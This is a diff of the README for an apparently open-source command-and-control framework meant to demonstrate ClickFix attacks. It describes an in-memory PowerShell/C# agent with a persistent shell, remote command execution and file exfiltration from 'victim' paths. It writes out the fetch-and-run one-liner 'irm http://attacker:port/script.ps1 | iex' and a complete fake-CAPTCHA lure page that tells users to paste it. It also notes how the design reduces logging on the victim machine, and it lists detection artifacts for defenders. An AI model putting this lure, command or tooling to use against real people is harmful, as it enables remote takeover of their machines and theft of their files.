@@ -1,11 +1,12 @@
 # Super-Simple-C2
-A minimal C2 framework for designed to demonstrate the potential of disposale AI generated tooling and the dangrs of ClickFix attacks. Released as an open research project.
+
+A minimal C2 framework designed to demonstrate the potential of disposable AI-generated tooling and the dangers of ClickFix attacks. Released as an open research project.
 
 DO NOT USE THIS ON A REAL ENGAGEMENT. NO OPSEC CONSIDERATIONS HAVE BEEN MADE.
 
 ## Overview
 
-Super-SimpleC2 consists of two components:
+Super-Simple-C2 consists of two components:
 
 1. **Server** (`server/server.py`) - A zero-dependency Python HTTP server that
    serves the agent script, manages task queues, and provides an interactive
@@ -16,39 +17,58 @@ Super-SimpleC2 consists of two components:
 
 ### Capabilities
 
-- **Command execution** - Run shell commands on the agent via `cmd.exe`
-- **File upload** - Exfiltrate files from the agent to the server
-- **File download** - Push files from the server to the agent
+- **Command execution** - Run shell commands on the agent via a persistent
+  `cmd.exe` process (stateful — working directory and environment persist
+  between commands)
+- **File download** - Pull files from the agent to the server (exfiltrate)
+- **File upload** - Push files from the server to the agent
 
 No additional capabilities are included by design.
 
 ## Architecture
 
 ```
-┌──────────────┐         HTTP          ┌──────────────┐
-│   Operator   │◄──────────────────────│   C2 Server  │
-│   CLI (Threading)                    │  (Python)    │
-└──────────────┘                       └──────┬───────┘
-                                              │
-                                    ┌─────────┴─────────┐
-                                    │  /script.ps1      │  (served via HTTP)
-                                    │  /api/register    │
-                                    │  /api/tasks/{id}  │
-                                    │  /api/results/{id}│
-                                    │  /api/upload/{id} │
-                                    │  /api/download/*  │
-                                    └─────────┬─────────┘
-                                              │
-                                    ┌─────────▼─────────┐
-                                    │   Agent (PS1+C#)  │
-                                    │   In-memory C#    │
-                                    │   Polling loop    │
-                                    └───────────────────┘
+┌──────────────┐                        ┌──────────────┐
+│   Operator   │                        │   C2 Server  │
+│   CLI        │◄──── in-process ──────│  (Python)    │
+│  (main thread)│                      │  HTTP + JSON │
+└──────────────┘                        └──────┬───────┘
+                                               │
+                                     ┌─────────┴─────────┐
+                                     │  /script.ps1        │  (served via HTTP)
+                                     │  /api/register      │
+                                     │  /api/tasks/{id}    │
+                                     │  /api/results/{id}  │
+                                     │  /api/serve_file/*  │  (upload: server→agent)
+                                     │  /api/submit_file/* │  (download: agent→server)
+                                     └─────────┬─────────┘
+                                               │
+                                     ┌─────────▼─────────┐
+                                     │   Agent (PS1+C#)   │
+                                     │   In-memory C#     │
+                                     │   Persistent shell │
+                                     │   Polling loop     │
+                                     └───────────────────┘
 ```
 
 The agent polls the server every 5 seconds for tasks. The server queues tasks
 from the operator CLI and serves them to agents on the next poll. Results are
 posted back and displayed in the operator console.
+
+### Persistent Shell
+
+The agent spawns a single `cmd.exe` process at startup with redirected
+stdin/stdout/stderr. Commands are written to stdin, and a unique GUID marker
+is echoed after each command to delimit output completion. Output is read
+asynchronously via `BeginOutputReadLine` / `BeginErrorReadLine`.
+
+This means:
+- Only one `cmd.exe` process is created for the lifetime of the agent
+- Working directory, environment variables, and shell state persist between
+  commands (e.g., `cd C:\temp` followed by `dir` works as expected)
+- No per-command process creation events (significantly quieter on Sysmon
+  Event ID 1 than spawning a new process per command)
+- If the shell exits unexpectedly, it is automatically reinitialized
 
 ## Server Setup
 
@@ -82,9 +102,9 @@ On startup, the server prints the ClickFix deployment command:
 |---|---|
 | `agents` | List all registered agents |
 | `use <id>` | Select an agent |
-| `exec <command>` | Execute a shell command on the selected agent |
-| `upload <path>` | Exfiltrate a file FROM the agent (agent reads local path) |
-| `download <server_file> <dest>` | Send a file TO the agent (agent writes to dest) |
+| `exec <command>` | Execute a shell command on the agent (persistent shell) |
+| `download <agent_path> [save_as]` | Pull a file FROM the agent to the server's current working directory |
+| `upload <server_file> [agent_dest]` | Push a file TO the agent from the server |
 | `results` | View task results from the selected agent |
 | `back` | Deselect current agent |
 | `exit` | Shut down the server |
@@ -96,9 +116,10 @@ The agent is a PowerShell script that:
 1. Receives the server URL (injected by the server at serve time via the
    `__SERVER_URL__` placeholder)
 2. Compiles embedded C# source code in memory using `CSharpCodeProvider`
-   (no file is written to disk for the assembly)
+   (no assembly is written to disk)
 3. Invokes the `Run` method via reflection
-4. Registers with the server, then enters a polling loop
+4. Initializes a persistent `cmd.exe` shell with redirected I/O
+5. Registers with the server, then enters a polling loop
 
 ### How the server URL injection works
 
@@ -119,36 +140,99 @@ irm http://attacker:port/script.ps1 | iex
 
 To demonstrate this in a lab:
 
-1. Start the SimpleC2 server
+1. Start the SuperSimpleC2 server
 2. Host a web page that simulates a ClickFix dialog (fake CAPTCHA, "fix" button,
    etc.) instructing the user to run the deployment command
 3. When a user executes the command, the agent loads in memory and calls back
 4. Use the operator CLI to interact with the agent
 
+### Example ClickFix HTML page
+
+A minimal example for lab use:
+
+```html
+<!DOCTYPE html>
+<html>
+<head><title>Verification Required</title></head>
+<body>
+  <h2>Human Verification Required</h2>
+  <p>To continue, please verify you are not a robot:</p>
+  <ol>
+    <li>Press <kbd>Windows + R</kbd></li>
+    <li>Type <code>powershell</code> and press Enter</li>
+    <li>Paste the following command and press Enter:</li>
+  </ol>
+  <pre><code>irm http://your-server:8443/script.ps1 | iex</code></pre>
+  <p>Verification will complete automatically.</p>
+</body>
+</html>
+```
 
 ## File Transfer
 
-### Upload (exfiltrate from agent)
+There are no dedicated upload/download folders. Files are transferred directly
+between the operator's current working directory and paths specified on the
+agent.
 
-Place a file on the target machine, then from the operator CLI:
+### Download (pull from agent to server)
+
+From the operator CLI:
 
 ```
-[c2:abc12345]> upload C:\Users\victim\Documents\secret.txt
+[c2:abc12345]> download C:\Users\victim\Documents\secret.txt
+```
+
+This copies `secret.txt` from the agent to the server's current working
+directory. You can optionally specify a save name:
+
+```
+[c2:abc12345]> download C:\Users\victim\Documents\secret.txt stolen.txt
 ```
 
 The agent reads the file, base64-encodes it, and POSTs it to the server. The
-file is saved in `server/uploads/`.
+file is saved to the server's CWD (or the specified `save_as` path).
 
-### Download (push to agent)
+### Upload (push from server to agent)
 
-Place a file in `server/uploads/` on the server, then:
+From the operator CLI:
 
 ```
-[c2:abc12345]> download payload.exe C:\Users\victim\AppData\Local\Temp\payload.exe
+[c2:abc12345]> upload payload.exe C:\Users\victim\AppData\Local\Temp\payload.exe
 ```
 
-The agent downloads the file from the server and writes it to the specified
-path on the target.
+This reads `payload.exe` from the server's current working directory and writes
+it to the specified path on the agent. If no destination is specified, the
+filename is used as the destination in the agent's working directory:
+
+```
+[c2:abc12345]> upload payload.exe
+```
+
+The agent fetches the file from the server via HTTP and writes it to the
+specified path on the target.
+
+## Detection Opportunities
+
+This tool is intentionally simple and leaves many artifacts that defenders can
+detect:
+
+**Network:**
+- Plain HTTP (no TLS) to a non-standard port
+- Predictable URL patterns (`/script.ps1`, `/api/tasks/`, `/api/register`)
+- Regular 5-second polling cadence
+- JSON payloads over HTTP
+
+**Endpoint (PowerShell):**
+- `irm | iex` pattern in command line (Script Block Logging Event ID 4104)
+- PowerShell process with network connections to non-standard ports
+- `CSharpCodeProvider` or `CodeDom.Compiler` in .NET assembly loads
+- In-memory assembly compilation
+- `System.Web.Script.Serialization.JavaScriptSerializer` loading
+
+**Endpoint (Process):**
+- Single long-lived `cmd.exe` child of a PowerShell process with redirected I/O
+- PowerShell spawning `cmd.exe` without a visible window
+- Network connections from PowerShell to non-standard ports
 
 ## Limitations
 
@@ -158,4 +242,14 @@ path on the target.
 - No persistence mechanism
 - No evasion techniques
 - CodeDom compilation may write temporary files in some .NET versions
+- Persistent shell has a 30-second timeout per command
 
+## Legal / Ethical Use
+
+This tool is provided for authorized security research, red team training, and
+detection engineering only. Only deploy against systems you own or have written
+authorization to test. The authors are not responsible for misuse.
+
+## License
+
+MIT
